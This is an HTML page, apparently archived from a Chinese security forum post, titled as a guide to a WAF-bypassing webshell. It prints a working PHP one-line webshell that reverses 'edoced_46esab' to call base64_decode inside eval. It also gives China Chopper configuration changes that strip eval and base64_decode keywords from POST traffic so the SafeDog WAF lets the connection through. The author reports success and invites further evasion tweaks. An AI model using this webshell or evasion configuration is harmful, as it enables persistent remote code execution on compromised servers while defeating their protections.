@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>过狗菜刀专用一句话简解及用法（不要再醉了）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>过狗菜刀专用一句话简解及用法（不要再醉了）</h1>
+
+<div class="meta">
+
+作者：了无痕
+
+<br>
+
+发布时间：2015-01-21 17:32:17
+
+<br>
+
+浏览：17864
+
+&nbsp;&nbsp;
+
+评论：52
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">过狗菜刀专用一句话简解及用法（不要再醉了）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-01-21 17:32:17</span>
+<span class="meta_comments"><a href="articles-29122.html#comments">52</a></span>
+                        <span class="meta_author"><a href="members-profile-3455.html" title="了无痕" rel="author" class="article-meta-data"><i class="fa fa-user"></i>了无痕</a></span>
+                        <span class="meta_eyes">17864</span>
+                        <span class="meta_thumbs_up">8</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">论坛有个哥们儿服务器上查出来个“特殊的”一句话，代码如下：<div id="code0"><pre><code class="php">&lt;?$Exp=strrev($_POST['x']);eval($Exp($_POST[z0]));</code></pre></div>原帖：<a href="https://www.t00ls.com/thread-29107-1-1.html" target="_blank">https://www.t00ls.com/thread-29107-1-1.html</a><br>
+<br>
+回帖的人基本都是醉了，因为里面有个大大的eval在那，所以大家都觉得这是个很SB的一句话，还过什么狗。。。<br>
+<br>
+事实上，这个一句话的确能过狗。而且它是个过狗菜刀专用马！可能是因为前不久狗更新了，导致过狗刀（小斧头）用不了了，所以作者对一句话进行了改造，就产生了这个专门用来过狗的一句话。<br>
+<br>
+<br>
+再讲解这个过狗马如何使用前，先纠正一个大多数人潜意识的错误：<br>
+<br>
+<font color="#ff0000">很多人都认为，一句话能过狗查杀就可以用菜刀连。也常常见到有人求过狗马（能用菜刀连）。</font><br>
+<br>
+其实，用菜刀过狗连接一句话 和 一句话过狗查杀完全是两码事。<br>
+<br>
+你可以做这样个实验，建个空白文件，然后用菜刀来连它，结果是:里面什么都没有，也照样被狗拦截，如图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012117250212f893668da0f6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012117250212f893668da0f6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+可见，用菜刀连接一句话被狗拦，和你的一句话里面代码没有一点儿关系。而是因为狗对POST数据包匹配了eval，base64_decode等关键字。发现危险则墙。<br>
+<br>
+<br>
+下面我们分析下如何配置自己的过狗菜刀：<br>
+<br>
+过狗刀原来的PHP配置（在Hatchet.ini文件中，现在已被查水表，用不成了）为<br>
+<br>
+PHP_POST_DATA==@eval($_POST[sb]($_POST[z0]));&amp;sb=base64_decode&amp;z0=<br>
+<br>
+菜刀中的z0 传递的是base64_encode密文，这个抓包就能看到，所以那个一句话中的变量$Exp必然是base64_decode这个值，strrev是个反转函数。故我们只需要post个x=edoced_46esab即可，帖子中也朋友说，在菜刀中配置一句话中加上&lt;O&gt;x=edoced_46esab&lt;/O&gt;，就可以连接。<br>
+<br>
+但是，这样做狗还是会拦，因为狗是通过POST包拦截的，配置中有eval，base64_decode等关键字。所以我们还必须修改菜刀配置文件：<br>
+<br>
+在修改前，先简单解释下PHP_POST_DATA后面为什么有两个“=”，<br>
+<br>
+PHP_POST_DATA==，第一个等号，是菜刀的配置文件给PHP_POST_DATA赋值，第二个等号是给菜刀中一句话密码赋值的。发包时，=@eval($_POST[sb]($_POST[z0]))前面会加上菜刀的密码。配置搞清楚了，再过狗，z0是密文，一句话中x用来传edoced_46esab。<br>
+<br>
+<font color="#ff0000">这样的话，我们直接修改原配置文件为：<br>
+<br>
+PHP_POST_DATA==edoced_46esab&amp;z0=</font><br>
+<br>
+如此，在菜刀密码中填写x,发包时正好和=edoced_46esab&amp;z0= 组成，x=edoced_46esab&amp;z0=密文<br>
+<br>
+开启菜刀测试，连接成功，狗不拦。如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501211725c18ba814107a9205.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501211725c18ba814107a9205.jpg" class="size-full visible animated" width="480px"></a></div>正常配置密码<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012117256372912138690c44.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012117256372912138690c44.jpg" class="size-full visible animated" width="480px"></a></div><br>
+连接无鸭梨<br>
+<br>
+ 回来看下，这个过狗马的作者好猥琐，它配合特定的过狗菜刀，让post中无任何关键词！完全是为过狗而生。。测试发现，这个一句话本身也可以过狗查杀。当然，可以再改造下，不出现eval，就更完美了。具体怎么弄，方法很多，自己搞了。<br>
+<br>
+<br>
+最后: <font color="#ff0000">骑着过狗马，拿着砍狗刀。。妈妈再也不用担心我被狗咬了。。。。</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/34/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3455.html"><span>了无痕</span></a><span class="posts">19篇文章</span><span class="posts">688篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
